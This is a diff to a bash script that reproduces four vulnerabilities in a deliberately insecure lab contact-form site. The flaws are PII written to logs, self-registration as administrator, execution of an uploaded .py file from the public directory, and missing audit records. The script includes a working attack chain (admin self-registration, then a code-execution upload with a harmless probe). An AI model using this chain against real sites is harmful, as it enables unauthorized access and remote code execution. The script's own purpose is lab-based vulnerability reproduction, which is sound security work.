@@ -12,14 +12,18 @@ trap 'rm -rf "$TMP_DIR"' EXIT
 
 fail() { echo "FAIL: $*" >&2; exit 1; }
 
-# http METHOD PATH OUTFILE [TOKEN] [JSON_BODY] -> HTTP ステータスを標準出力へ
+# http METHOD PATH OUTFILE [AUTH_HEADER_FILE] [JSON_BODY] -> HTTP ステータスを標準出力へ
+# 認可ヘッダーはファイル経由で渡す（コマンド引数にトークンを出さない）
 http() {
-  local method="$1" path="$2" out="$3" token="${4:-}" body="${5:-}"
+  local method="$1" path="$2" out="$3" auth="${4:-}" body="${5:-}"
   local args=(-s -o "$out" -w '%{http_code}' -m 10 -X "$method")
-  [[ -n "$token" ]] && args+=(-H "Authorization: Bearer ${token}")
-  [[ -n "$body" ]] && args+=(-H "Content-Type: application/json" --data-binary "$body")
+  if [[ -n "$auth" ]]; then args+=(-H "@${auth}"); fi
+  if [[ -n "$body" ]]; then args+=(-H "Content-Type: application/json" --data-binary "$body"); fi
   curl "${args[@]}" "${BASE_URL}${path}" || echo "000"
 }
+
+# 失敗しても止めずに "ERR" を返す psql（失敗は直後の判定で FAIL として扱う）
+psql_q() { docker compose exec -T db psql -U postgres -d lab_site -t -A -v ON_ERROR_STOP=1 -c "$1" 2>/dev/null | tr -d '[:space:]' || echo "ERR"; }
 
 json_get() { python3 -c 'import json,sys; d=json.load(open(sys.argv[1],encoding="utf-8")); print(d.get(sys.argv[2],""))' "$1" "$2"; }
 
@@ -35,15 +39,15 @@ for _ in $(seq 1 40); do
 done
 [[ "$ready_ok" -eq 1 ]] || fail "jusnity-contact-site-lab did not become ready on ${BASE_URL} (another service on this port?)"
 
-audit_before="$(docker compose exec -T records sh -c 'cat /data/audit.jsonl | wc -l' | tr -d '[:space:]')"
+audit_before="$(docker compose exec -T records sh -c 'cat /data/audit.jsonl | wc -l' | tr -d '[:space:]' || echo ERR)"
 [[ "$audit_before" =~ ^[0-9]+$ ]] || fail "could not read records audit store (got '${audit_before}')"
 
 echo "=== [1] Layer 1: contact form PII is kept inside the site environment (DB mail log + container log) ==="
 email="repro.${RUN_ID}@example.invalid"
 code="$(http POST /api/contact "$TMP_DIR/contact.json" "" "{\"name\":\"山田 太郎\",\"email\":\"${email}\",\"address\":\"東京都サンプル区9-9-9\",\"phone\":\"090-0000-0099\",\"message\":\"REPRO-${RUN_ID}\"}")"
 [[ "$code" == "201" ]] || fail "contact form expected 201, got ${code}"
-db_hit="$(docker compose exec -T db psql -U postgres -d lab_site -t -A -c "SELECT count(*) FROM contact_mail_log WHERE sender_email = '${email}' AND sender_phone = '090-0000-0099';" | tr -d '[:space:]')"
-seed_cnt="$(docker compose exec -T db psql -U postgres -d lab_site -t -A -c "SELECT count(*) FROM contact_mail_log WHERE receipt_id LIKE 'R-seed%';" | tr -d '[:space:]')"
+db_hit="$(psql_q "SELECT count(*) FROM contact_mail_log WHERE sender_email = '${email}' AND sender_phone = '090-0000-0099';")"
+seed_cnt="$(psql_q "SELECT count(*) FROM contact_mail_log WHERE receipt_id LIKE 'R-seed%';")"
 [[ "$db_hit" == "1" && "$seed_cnt" == "6" ]] || fail "expected new submission (1) and 6 past submissions in site DB, got new=${db_hit} past=${seed_cnt}"
 if ! docker compose logs --no-color api 2>/dev/null | grep -qF -- "$email"; then
   fail "expected the mail body to be written to the api container log"
@@ -56,15 +60,15 @@ code="$(http POST /api/register "$TMP_DIR/reg.json" "" "{\"username\":\"${intrud
 [[ "$code" == "201" && "$(json_get "$TMP_DIR/reg.json" role)" == "administrator" ]] || fail "expected self-registration as administrator (code=${code})"
 code="$(http POST /api/login "$TMP_DIR/login.json" "" "{\"username\":\"${intruder}\",\"password\":\"Intruder-Pass-2026\"}")"
 [[ "$code" == "200" ]] || fail "intruder login expected 200, got ${code}"
-tok="$(json_get "$TMP_DIR/login.json" token)"
-code="$(http GET /admin/api/mail-log "$TMP_DIR/maillog.json" "$tok")"
+python3 -c 'import json,sys; t=json.load(open(sys.argv[1],encoding="utf-8")).get("token",""); sys.exit(1) if not t else open(sys.argv[2],"w").write("Authorization: Bearer "+t+"\n")' "$TMP_DIR/login.json" "$TMP_DIR/intruder.auth" || fail "intruder login returned no token"
+code="$(http GET /admin/api/mail-log "$TMP_DIR/maillog.json" "$TMP_DIR/intruder.auth")"
 [[ "$code" == "200" ]] || fail "intruder admin mail-log expected 200, got ${code}"
 grep -qF "山田 太郎" "$TMP_DIR/maillog.json" || fail "expected mail-log to expose stored names"
 echo "REPRODUCED [2]: self-registered '${intruder}' as administrator and read the stored mail log."
 
 echo "=== [3] Layer 3: an uploaded .py file is executed from the public directory ==="
 probe_b64="$(printf 'def render():\n    return "LAB_BD_" + str(6 * 7) + "_EXECUTED"\n' | base64 | tr -d '\n')"
-code="$(http POST /admin/api/media "$TMP_DIR/up.json" "$tok" "{\"filename\":\"lab_probe_${RUN_ID}.py\",\"content_b64\":\"${probe_b64}\"}")"
+code="$(http POST /admin/api/media "$TMP_DIR/up.json" "$TMP_DIR/intruder.auth" "{\"filename\":\"lab_probe_${RUN_ID}.py\",\"content_b64\":\"${probe_b64}\"}")"
 [[ "$code" == "201" ]] || fail "probe upload expected 201, got ${code}"
 url="$(json_get "$TMP_DIR/up.json" url)"
 code="$(http GET "$url" "$TMP_DIR/probe.html")"
@@ -73,16 +77,16 @@ writable="$(docker compose exec -T api python3 -c 'import os; d=os.path.realpath
 try:
     open(p,"w").close(); os.remove(p); print("writable")
 except OSError:
-    print("readonly")')"
+    print("readonly")' | tr -d '[:space:]' || echo ERR)"
 [[ "$writable" == "writable" ]] || fail "expected the app code directory to be writable by the app process"
 echo "REPRODUCED [3]: '${url}' was executed (LAB_BD_42_EXECUTED) and the code directory is writable."
 
 echo "=== [4] Layer 4: none of the above left a security record outside the site ==="
 code="$(http POST /api/login "$TMP_DIR/bad.json" "" '{"username":"lab_admin","password":"Wrong-Pass-For-Repro"}')"
 [[ "$code" == "401" ]] || fail "wrong-password login expected 401, got ${code}"
-audit_after="$(docker compose exec -T records sh -c 'cat /data/audit.jsonl | wc -l' | tr -d '[:space:]')"
+audit_after="$(docker compose exec -T records sh -c 'cat /data/audit.jsonl | wc -l' | tr -d '[:space:]' || echo ERR)"
 [[ "$audit_after" == "$audit_before" ]] || fail "expected no new audit records on vulnerable main (before=${audit_before}, after=${audit_after})"
-audit_tables="$(docker compose exec -T db psql -U postgres -d lab_site -t -A -c "SELECT count(*) FROM information_schema.tables WHERE table_schema='public' AND table_name ILIKE '%audit%';" | tr -d '[:space:]')"
+audit_tables="$(psql_q "SELECT count(*) FROM information_schema.tables WHERE table_schema='public' AND table_name ILIKE '%audit%';")"
 [[ "$audit_tables" == "0" ]] || fail "expected no audit table in the site DB, got ${audit_tables}"
 echo "REPRODUCED [4]: account creation, admin use, upload and failed login left 0 security records."
 
